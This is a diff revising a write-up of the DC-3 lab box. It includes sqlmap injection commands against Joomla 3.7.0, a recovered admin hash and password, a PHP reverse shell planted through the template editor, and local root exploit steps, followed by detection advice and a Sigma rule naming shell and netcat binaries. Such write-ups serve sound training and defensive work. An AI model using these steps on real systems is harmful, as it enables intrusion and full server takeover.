@@ -1,10 +1,10 @@
 ---
-title: "VulnHub DC-3: Joomla SQLi to root via eBPF double-fdput"
-attack: [T1595.002, T1190, T1110.002, T1078, T1505.003, T1059.004, T1068]
-tools: [nmap, gobuster, joomscan, sqlmap, netcat, gcc]
+title: "DC-3: Joomla SQLi to Root via eBPF double-fdput"
+attack: [T1595.001, T1595.002, T1595.003, T1190, T1110.002, T1078, T1505.003, T1059.004, T1105, T1068]
+tools: [Nmap, Gobuster, JoomScan, sqlmap, netcat, gcc]
 ---
 
-# VulnHub DC-3: Joomla SQLi to root via eBPF double-fdput
+# DC-3: Joomla SQLi to Root via eBPF double-fdput
 
 ## Objective
 
@@ -14,68 +14,46 @@ by the box.
 
 ## What I did
 
-1. Host discovery and a full TCP service/version scan against the target:
+1. Found the target and ran a service scan (`-A` covers Nmap's 1,000 most common ports):
    ```
    nmap -sn 192.168.56.0/24
    nmap 192.168.56.115 -A
    ```
-   Only TCP/80 open — Apache 2.4.18 (Ubuntu), fingerprinted by `http-generator` as Joomla.
+   Only TCP port 80 was open: Apache 2.4.18 (Ubuntu), identified by `http-generator` as Joomla.
 
-2. Added a hosts-file entry (`192.168.56.115 dc-3`) and enumerated content:
+2. Added `192.168.56.115 dc-3` to `/etc/hosts` and enumerated the site:
    ```
    gobuster dir -u http://dc-3 -w /usr/share/wordlists/dirb/common.txt
    joomscan -u http://dc-3
    ```
-   Confirmed Joomla **3.7.0**, admin panel at `/administrator/`, directory listing exposed on
-   several `administrator/*` and `images/banners` paths, no `robots.txt`.
+   JoomScan reported Joomla **3.7.0**, an admin panel at `/administrator/`, directory listing on several `administrator/*` paths and `images/banners`, and no `robots.txt`. It also said "Target Joomla core is not vulnerable", which was wrong (next step).
 
-3. Joomla 3.7.0 is vulnerable to a pre-authentication SQL injection in the `com_fields`
-   component (CVE-2017-8917 / EDB-42033), via the `list[fullordering]` parameter on the
-   `fields` view. Confirmed and exploited with sqlmap:
+3. Joomla 3.7.0 is vulnerable to an SQL injection in the `com_fields` component that needs no login (CVE-2017-8917, EDB-42033), through the `list[fullordering]` parameter. Confirmed it with sqlmap:
    ```
    sqlmap -u "http://192.168.56.115/index.php?option=com_fields&view=fields&layout=modal&list[fullordering]=updatexml" \
-     --risk=3 --level=5 --random-agent --dbs -p "list[fullordering]"
+     --risk=3 --level=5 --random-agent --dbs -p list[fullordering]
    ```
-   Both an error-based (`UPDATEXML`) and a time-based blind injection point were confirmed.
-   Backend: MySQL on Ubuntu 16.04/16.10. Five databases enumerated, `joomladb` being the
-   target.
+   sqlmap confirmed an error-based injection (`UPDATEXML`) and a time-based blind one. The back end was MySQL on Ubuntu 16.04 or 16.10. Of the five databases listed, `joomladb` was the target.
 
-4. Dumped the Joomla users table via the same injection point:
+4. Used the same injection point to list the columns of the Joomla users table and recover the `admin` account's bcrypt password hash:
    ```
-   sqlmap -u "..." --risk=3 --level=5 --columns --dump -p "list[fullordering]"
-   sqlmap -u "..." --risk=3 --level=5 --password,username --dump -p "list[fullordering]"
+   $2y$10$DpfpYjADpejngxNh9GnmCeyIHCWpL97CVRnGeZsVJwR0kWFlfB1Zu
    ```
-   Recovered one admin account: username `admin`, bcrypt password hash —
-   `$2y$10$YADpejngxNh9GnmCeyIHCWpL97CVRnGeZsVJvR0kWFlfB1Zu`.
 
-5. Cracked the bcrypt hash against a public hash-lookup service (resolved instantly, so I
-   didn't need to spin up hashcat/john locally) — cracked to `snoopy`.
+5. Looked the hash up in a public hash-cracking service, which returned `snoopy` straight away, so I didn't need to run hashcat or John locally.
 
-6. Logged into `/administrator` with the recovered credentials. Joomla lets an authenticated
-   admin edit template PHP files directly under System → Templates → Templates → Editor —
-   anything saved there is written straight to disk under `templates/<name>/` and served over
-   HTTP, which is a direct authenticated-RCE primitive with no further vulnerability needed.
-   Took the standard pentestmonkey `php-reverse-shell.php`, pointed `$ip`/`$port` at my Kali box
-   (192.168.56.102:4444), created a new file through the Beez3 template's editor, and saved it.
+6. Logged in to `/administrator` with those credentials. Joomla lets an administrator edit template PHP files in the browser, and anything saved there is written to `templates/<name>/` and served over HTTP. That gives authenticated RCE without any further vulnerability. I copied the pentestmonkey `php-reverse-shell.php` from Kali, set its address and port, and saved it as `reverse-shell.php` through the template editor.
 
-7. Started a listener and triggered the shell over HTTP:
+7. Requested the file in the browser at `/templates/protostar/reverse-shell.php`. The first attempt failed with "Connection refused (111)" because of a wrong address in the payload (see Mistakes and corrections). With the address corrected, my listener caught the shell:
    ```
    nc -nvlp 4444
-   ```
-   Browsing to the deployed PHP file (served under the `protostar` template path) returned a
-   reverse connection once the listener was up — the first attempt, before the listener was
-   started, failed with "connection refused" as expected.
-   ```
    connect to [192.168.56.102] from (UNKNOWN) [192.168.56.115] 35072
    uid=33(www-data) gid=33(www-data) groups=33(www-data)
    ```
 
-8. Basic enumeration as `www-data`: `/etc/passwd` shows one interactive user, `dc3`
-   (uid 1000); kernel is `4.4.0-21-generic` — an Ubuntu 16.04-era kernel, which is a known
-   local-root candidate.
+8. Basic enumeration as `www-data`: `/etc/passwd` showed one ordinary user, `dc3` (uid 1000), whose home directory held nothing useful. The kernel was `4.4.0-21-generic`, from the Ubuntu 16.04 release, which is a known candidate for local root exploits.
 
-9. Privilege escalation via the eBPF `bpf(BPF_PROG_LOAD)` double-`fdput()` local root exploit
-   for Ubuntu 16.04 / kernel 4.4.x (CVE-2016-4557, EDB-39772):
+9. Escalated with the public exploit for the eBPF `bpf(BPF_PROG_LOAD)` double-`fdput()` flaw (CVE-2016-4557, EDB-39772). My first download failed with "Permission denied" because `www-data` couldn't write to that directory, so I worked in `/tmp`:
    ```
    tar -xf exploit.tar
    cd ebpf_mapfd_doubleput_exploit
@@ -86,20 +64,16 @@ by the box.
    # uid=0(root) gid=0(root) groups=0(root),33(www-data)
    ```
 
-10. Confirmed root: `cd /root && cat the-flag.txt` — the box's own completion message, no
-    `flag{}`-style token to capture.
+10. Confirmed root by reading `/root/the-flag.txt`, which holds the box's own completion message.
 
 ## What I found
 
-A full compromise chain from an unauthenticated SQL injection to root, with every step after
-the initial SQLi being avoidable on its own:
+The chain runs from an SQL injection that needs no login to root, and each later step could have been stopped on its own:
 
-- Joomla 3.7.0's `com_fields` component is injectable pre-auth (CVE-2017-8917).
-- The admin account used a dictionary-guessable password behind its bcrypt hash — the SQLi only
-  got me the hash, the weak password is what actually broke the account.
-- Joomla's built-in template editor turns any admin login into unauthenticated-equivalent RCE —
-  this isn't a bug, it's intended functionality that has no business being left reachable.
-- The kernel (4.4.0-21) was vulnerable to a public, pre-built local-root exploit.
+- Joomla 3.7.0's `com_fields` component can be injected without logging in (CVE-2017-8917).
+- The admin account had a weak password. The injection only gave me the bcrypt hash; the weak password is what broke the account.
+- Joomla's template editor turns any administrator login into authenticated RCE. This is intended behaviour rather than a bug, so access to it has to be controlled.
+- The kernel (4.4.0-21) was vulnerable to a public local root exploit.
 
 ## How I found it
 
@@ -149,38 +123,34 @@ the initial SQLi being avoidable on its own:
 ![running the exploit — root privileges obtained](images/dc3/33.png)
 ![root shell, flag file read](images/dc3/34.png)
 
+## Mistakes and corrections
+
+- **Reverse shell pointed at the target itself.** In my first version of the payload, `$ip` was set to `192.168.56.115`, which is DC-3's own address. The shell tried to call back to the target, where nothing was listening, and failed with "Connection refused". The address has to be the attacker's listener, `192.168.56.102`.
+- **Invalid sqlmap option.** I typed `--password,username --dump`, which isn't a valid sqlmap option. Naming columns is done with `-C`, for example `-D joomladb -T '#__users' -C username,password --dump`.
+- **Trusting one scanner.** JoomScan said the Joomla core wasn't vulnerable, but the version it reported is affected by a public CVE. The version number matters more than the verdict.
+
 ## Detection
 
-This chain leaves a distinct trail at every stage:
+This chain leaves a trail at most stages:
 
-- **Pre-auth SQLi (CVE-2017-8917):** `UPDATEXML`/`SLEEP`-based payloads and repeated requests to
-  `index.php?option=com_fields&view=fields&layout=modal` with a `list[fullordering]` parameter
-  containing SQL keywords, in web server access logs. A WAF/IDS signature on `UPDATEXML(`,
-  `SLEEP(`, or `SELECT.*FROM` inside the `list[fullordering]` query parameter would catch this
-  specific CVE directly.
-- **Credential cracking:** not something the target can log — this is an attacker-side step
-  (bcrypt hash cracked offline/via a lookup service), so the only control here is password
-  policy, not detection.
-- **Template-editor web shell:** a `POST` to `/administrator/index.php?option=com_templates&...`
-  followed shortly after by a new or modified `.php` file appearing under `templates/*/` that
-  wasn't part of a normal extension install/update is a strong indicator. File-integrity
-  monitoring on the Joomla `templates/` tree, or Joomla's own `#__action_logs` table (which
-  records admin "User action" events including template edits), both surface this.
-- **Reverse shell spawn:** `www-data` (the web server's own process) spawning `/bin/sh` or `nc`
-  as a child process is almost never legitimate — classic EDR/Sysmon process-tree detection.
-- **Kernel exploit compile-and-run:** `gcc`/`cc1` and then an unexpected ELF binary being
-  executed, both with `www-data` as the parent process, followed by a privilege change to
-  `uid=0` inside the same process tree, is a high-fidelity signal regardless of which specific
-  kernel CVE is in play.
+- **SQL injection (CVE-2017-8917):** repeated requests to `index.php?option=com_fields&view=fields&layout=modal` with SQL keywords such as `UPDATEXML(`, `SLEEP(` or `SELECT` inside the `list[fullordering]` parameter. These show up in web server access logs. sqlmap's run here also caused 2,966 HTTP 500 errors, which is a signal on its own.
+- **Hash cracking:** the target can't log this, because it happens on the attacker's side. The controls are strong passwords and fixing the injection.
+- **Web shell through the template editor:** a POST to `/administrator/index.php?option=com_templates&...` followed by a new or changed `.php` file under `templates/` that wasn't part of an extension install or update. File-integrity monitoring on that directory catches it.
+- **Reverse shell:** the web server process starting `/bin/sh` or `nc` is rarely legitimate.
+- **Kernel exploit:** `gcc` and then an unknown binary running as `www-data`, followed by a process in the same tree with uid 0.
 
-A minimal Sigma rule for the reverse-shell spawn (syntax-checked only, never run against real
-logs):
+Example Sigma rule for the reverse shell. The syntax has been checked with `sigma check`, but I haven't tested it against real logs.
 
 ```yaml
-title: Web Server Process Spawning a Shell
+title: Web Server Process Spawning a Shell or Netcat
+id: e5fc4599-465b-4582-ba6e-fe2a92dc88dc
 status: experimental
-description: Detects a web server worker process (e.g. www-data/apache/nginx) spawning an
-    interactive shell, consistent with a web shell or injected reverse shell.
+description: Detects a web server or PHP worker starting a shell or netcat, consistent with a web shell or injected reverse shell.
+tags:
+    - attack.persistence
+    - attack.t1505.003
+    - attack.execution
+    - attack.t1059.004
 logsource:
     category: process_creation
     product: linux
@@ -188,21 +158,34 @@ detection:
     selection:
         ParentImage|endswith:
             - '/apache2'
-            - '/php-fpm'
             - '/httpd'
+            - '/nginx'
         Image|endswith:
             - '/sh'
             - '/bash'
+            - '/dash'
             - '/nc'
             - '/ncat'
-    condition: selection
+            - '/nc.traditional'
+            - '/nc.openbsd'
+    selection_php:
+        ParentImage|contains: '/php-fpm'
+        Image|endswith:
+            - '/sh'
+            - '/bash'
+            - '/dash'
+            - '/nc'
+            - '/ncat'
+            - '/nc.traditional'
+            - '/nc.openbsd'
+    condition: 1 of selection*
 falsepositives:
-    - Legitimate CGI scripts that shell out (rare, should be allow-listed by path)
+    - Web applications that run system commands on purpose, for example to convert files
 level: high
 ```
 
+The rule names `dash` and the two netcat variants because `/bin/sh` and `nc` are usually links to them on Debian and Ubuntu, and a process event normally records the real binary.
+
 ## Tools used
 
-nmap, gobuster, joomscan, sqlmap, a public bcrypt hash-lookup service, the pentestmonkey
-`php-reverse-shell.php`, netcat, the public eBPF `bpf(BPF_PROG_LOAD)` double-`fdput()` local-root
-exploit (EDB-39772) and gcc to build it.
+Nmap, Gobuster, JoomScan, sqlmap, a public hash-lookup service, the pentestmonkey `php-reverse-shell.php`, netcat, gcc and the public eBPF double-`fdput()` exploit (EDB-39772).
